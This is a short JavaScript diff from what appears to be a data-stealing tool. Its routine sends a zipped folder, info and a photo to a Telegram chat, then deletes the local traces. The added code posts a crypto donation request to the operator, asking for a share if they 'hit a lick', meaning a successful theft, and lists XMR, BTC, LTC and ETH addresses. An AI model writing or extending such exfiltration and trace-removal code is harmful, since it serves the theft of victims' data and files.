@@ -414,6 +414,20 @@
             } catch (notifyErr) {}
           }
         }
+        const donationText =
+          "hey i make free software if you hit a lick using this tool consider donating for the work that i do it motivates me to make new projects like this\n\n" +
+          "XMR: 88LRm3dh75m4eoaL8Px63ZcnKXk2K5aQP8XWh6g6D25K1cJKWpwce6xU8BJN2XDYVWGWdQonBAnVFgLPj9gfwxvD4cuUp4u\n" +
+          "BTC: bc1qvmhp97dzafkqg8gv0v9es836sfh7j0vngy6zhl\n" +
+          "LTC: ltc1q63fxmlvxg57w6e9czwx2uqcw8dnswm8xjfg2er\n" +
+          "ETH: 0x107d5a8Ef68c2CBf5D26072cC673d4076653f823";
+        let donationMessageId = null;
+        try {
+          const donationForm = new FormData();
+          donationForm.append("chat_id", String(chatId));
+          donationForm.append("text", donationText);
+          const donationResult = await callTelegram("sendMessage", donationForm, 15000);
+          donationMessageId = donationResult.message_id || null;
+        } catch (donationErr) {}
         await o.a.remove(resolvedFolder).catch(() => {});
         await o.a.remove(zipPath).catch(() => {});
         return {
@@ -423,6 +437,7 @@
           infoMessageId,
           documentMessageId: docResult.message_id,
           errorsMessageId,
+          donationMessageId,
           photoError: photoError || undefined,
           fileName: zipName,
           bytes: zipBuf.length,
